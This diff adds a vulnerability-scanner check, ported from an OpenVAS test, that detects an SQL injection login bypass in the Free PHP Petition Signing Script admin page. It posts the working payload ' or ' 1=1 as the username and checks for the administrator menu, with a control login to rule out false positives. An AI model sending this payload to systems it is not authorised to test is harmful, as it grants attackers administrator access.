@@ -1,0 +1,126 @@
+# Free PHP Petition Signing Script — SQL injection authentication bypass in signing_system-admin/index.php
+#
+# The administration login of the "Signing System" petition script (Rediscussed.com) builds its login query
+# from the username without escaping, so the username ' or ' 1=1 logs in as the administrator. No NVD CVE is
+# tracked for the issue here (BID 34273).
+#
+# Detection (QoD 75): the admin page must carry the "Signing System" and "Script by Rediscussed.com" strings
+# (the gate), then POST username=' or ' 1=1&password= must return an administrator page holding both the Log Out
+# link (logout.php) and the Add Topic link (add-topic.php). A control POST with a random user name and password
+# must NOT return them, which rules out pages that show the admin menu to everybody; an unanswered control
+# withholds the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/gb_php_petition_34273.nasl (GPL-2.0-only).
+# Improvement over the NVT: the wrong-login control.
+uid: 2e8f6a41-7d3b-4b95-a1c0-8f5d93e7b26a
+name: "Free PHP Petition Signing Script admin login SQL injection"
+description: |
+  Detects the SQL injection authentication bypass in the administration login of the Free PHP Petition
+  Signing Script.
+
+  The test checks that signing_system-admin/index.php carries the script's "Signing System" and
+  "Script by Rediscussed.com" strings, posts the username ' or ' 1=1 with an empty password and reports the
+  finding when the answer holds the administrator's Log Out and Add Topic links. A control login with a random
+  user name and password must not return them, which rules out pages that show that menu to everybody.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [php-petition, signing-system, sqli, auth-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/34273"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ u: "noctis" + rand_hex(4), p: "noctis" + rand_hex(6) }
+    store_as: q
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/petition", "", "/petitions", "/signing_system"]
+      var: adir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/signing_system-admin/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate
+
+  - id: inj
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/signing_system-admin/index.php"
+    condition: 'gate.status == 200 && type_of(gate.body) == "string" && ereg("Signing System", gate.body) && ereg("Script by Rediscussed\\.com", gate.body)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "username=%27%20or%20%27%201=1&password="
+    store_as: inj
+
+  - id: ctl
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/signing_system-admin/index.php"
+    condition: 'inj.status == 200 && type_of(inj.body) == "string" && ereg("logout\\.php[^>]*>Log Out</a>", inj.body) && ereg("add-topic\\.php[^>]*>Add Topic</a>", inj.body)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "username={{q.u}}&password={{q.p}}"
+    store_as: ctl
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'inj.status == 200 && ctl.status > 0 && type_of(inj.body) == "string" && type_of(ctl.body) == "string"'
+    code: |
+      let m1 = "logout\\.php[^>]*>Log Out</a>";
+      let m2 = "add-topic\\.php[^>]*>Add Topic</a>";
+      #{ ok: ereg(m1, inj.body) && ereg(m2, inj.body) && !(ereg(m1, ctl.body) || ereg(m2, ctl.body)) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Free PHP Petition Signing Script admin login SQL injection"
+        description: "The administration login of this petition script accepted the user name ' or ' 1=1 with an empty password and returned the administrator menu (Log Out and Add Topic links), while a random login did not: the user name is inserted into the login query without escaping, so anyone can log in as the administrator."
+        remediation: "The script is no longer maintained; remove it, or restrict signing_system-admin/ to a trusted network and escape the login parameters."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{adir}}/signing_system-admin/index.php with username=' or ' 1=1 returned the administrator menu on port {{port}}; a random login did not"
+      stop: true
